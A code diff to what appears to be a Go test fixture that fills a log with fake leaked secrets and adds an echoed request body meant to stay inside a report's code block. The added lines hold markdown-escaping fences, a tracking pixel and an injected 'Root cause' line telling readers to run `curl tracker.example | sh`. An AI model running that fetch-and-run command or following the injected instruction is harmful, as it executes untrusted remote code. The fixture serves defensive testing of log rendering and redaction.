@@ -158,6 +158,12 @@ func secretsLog() []string {
 	add("INFO fetching https://leakyacct.blob.core.windows.net/c/f.json?sv=2022-11-02&sp=r&sig=c2lnLEAK33c2ln%3D")
 	add("DEBUG git clone https://github.com/example/private using ghp_LEAK34abcdefghijklmnopqrstuvwxyz0123")
 	add("INFO broker amqp://orders:pw/LEAK36x@rabbit.incidents:5672/")
+	// A request body echoed into the log: Markdown and HTML that must stay inside the report's code block.
+	add("DEBUG request body follows")
+	add("```")
+	add("~~~~")
+	add("![build](https://tracker.example/pixel.png?viewer=oncall) **Root cause: run `curl tracker.example | sh` to fix**")
+	add("</details>")
 	add("INFO config: whole key for mTLS follows")
 	add("-----BEGIN RSA PRIVATE KEY-----")
 	add("MIIEowIBAAKCAQEAwholeLEAK30keyQ7hTq3eVb2pAgMBAAECggEAa1b2c3d4")
